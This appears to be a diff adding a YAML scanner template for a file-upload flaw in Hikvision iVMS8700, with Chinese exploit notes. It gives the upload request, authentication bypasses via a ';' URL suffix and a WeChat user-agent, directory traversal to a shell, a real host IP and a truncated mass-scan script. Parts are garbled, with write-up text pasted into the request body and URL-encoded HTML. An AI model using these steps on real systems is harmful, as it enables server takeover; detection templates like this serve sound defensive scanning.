@@ -1,0 +1,149 @@
+Id:
+VulnIde: 'vuln-Tss-4760'
+Name: '海康威视iVMS8700文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/msp/home/upload.action;getPic?&type=ios'
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=--------884337038
+      user-agent: MicroMessenger
+    PostData: |-
+      ----------884337038
+      Content-Disposition: form-data; name="file";filename="1.ipa"
+      123
+      ----------884337038--
+      无错误信息，即为成功
+      访问被自动解压的shell，/msp/upload/ios/是固定路径,1为上传的文件名，2.jsp是压缩包里面的文件名。
+      漏洞复现成功
+      收起
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】海康威视iVMS8700文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E海康威视iVMS8700文件上传漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/\u6d77\u5eb7\u5a01\u89c6iVMS8700\u6587\u4ef6\u4e0a\u4f20\u6f0f\u6d1e.docx" title="海康威视iVMS8700文件上传漏洞.docx"%3E海康威视iVMS8700文件上传漏洞.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  代码分析
+  安装后把代码脱下来
+  通过看payload发现这个漏洞非常简单，可轻松找到漏洞点
+  跟进关键代码
+  进来后发现，如果类型是ios就会直接copy到指定目录下。
+  继续跟入，解析ipa包
+  继续跟入
+  最后发现，就是对传入的ipa，进行解压。利用目录穿越即可getshell
+  但是这样的任意上传是需要进行权限验证的，如何绕过？
+  先来看看权限认证部分，这里有好几个拦截器。看名称可以看出第一个，跟auth有关，最后一个跟user有关。
+  主要逻辑，在user拦截器里面，可以看到这里忽略列表是通过ensWith进行判断的，这就是权限绕过的常客。
+  可用的后缀很多，直接用;绕过
+  所以构造出来的payload就是/upload.action;login
+  除了拦截器，还有一处过滤器需要绕过。在web.xml处找到CASFilter，会对所有action后缀进行拦截。
+  该方法会判断是否来自微信，判断ua来自微信，则不满足条件，不进行权限校验
+  收起
+  漏洞利用与分析
+  http://81.63.178.141/conf/pro.properties
+  访问/conf/pro.properties可看到版本号
+  通过写py脚本，跑fofa指纹结果，发现最新版就是V2.9_20171220
+  import requests
+  import warnings
+  requests.packages.urllib3.disable_warnings
+  warnings.filterwarnings("ignore")
+  if __name__ == '__main__':
+  with open("url.txt","r") as f:
+  while True:
+  line = f.readline()
+  if not line:
+  bre
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-5634）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105634
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 海康威视iVMS8700文件上传漏洞
+    Description: |
+      【语料描述】海康威视iVMS8700文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E海康威视iVMS8700文件上传漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/\u6d77\u5eb7\u5a01\u89c6iVMS8700\u6587\u4ef6\u4e0a\u4f20\u6f0f\u6d1e.docx" title="海康威视iVMS8700文件上传漏洞.docx"%3E海康威视iVMS8700文件上传漏洞.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      代码分析
+      安装后把代码脱下来
+      通过看payload发现这个漏洞非常简单，可轻松找到漏洞点
+      跟进关键代码
+      进来后发现，如果类型是ios就会直接copy到指定目录下。
+      继续跟入，解析ipa包
+      继续跟入
+      最后发现，就是对传入的ipa，进行解压。利用目录穿越即可getshell
+      但是这样的任意上传是需要进行权限验证的，如何绕过？
+      先来看看权限认证部分，这里有好几个拦截器。看名称可以看出第一个，跟auth有关，最后一个跟user有关。
+      主要逻辑，在user拦截器里面，可以看到这里忽略列表是通过ensWith进行判断的，这就是权限绕过的常客。
+      可用的后缀很多，直接用;绕过
+      所以构造出来的payload就是/upload.action;login
+      除了拦截器，还有一处过滤器需要绕过。在web.xml处找到CASFilter，会对所有action后缀进行拦截。
+      该方法会判断是否来自微信，判断ua来自微信，则不满足条件，不进行权限校验
+      收起
+      漏洞利用与分析
+      http://81.63.178.141/conf/pro.properties
+      访问/conf/pro.properties可看到版本号
+      通过写py脚本，跑fofa指纹结果，发现最新版就是V2.9_20171220
+      import requests
+      import warnings
+      requests.packages.urllib3.disable_warnings
+      warnings.filterwarnings("ignore")
+      if __name__ == '__main__':
+      with open("url.txt","r") as f:
+      while True:
+      line = f.readline()
+      if not line:
+      bre
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-5634）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-5634)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-5634). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
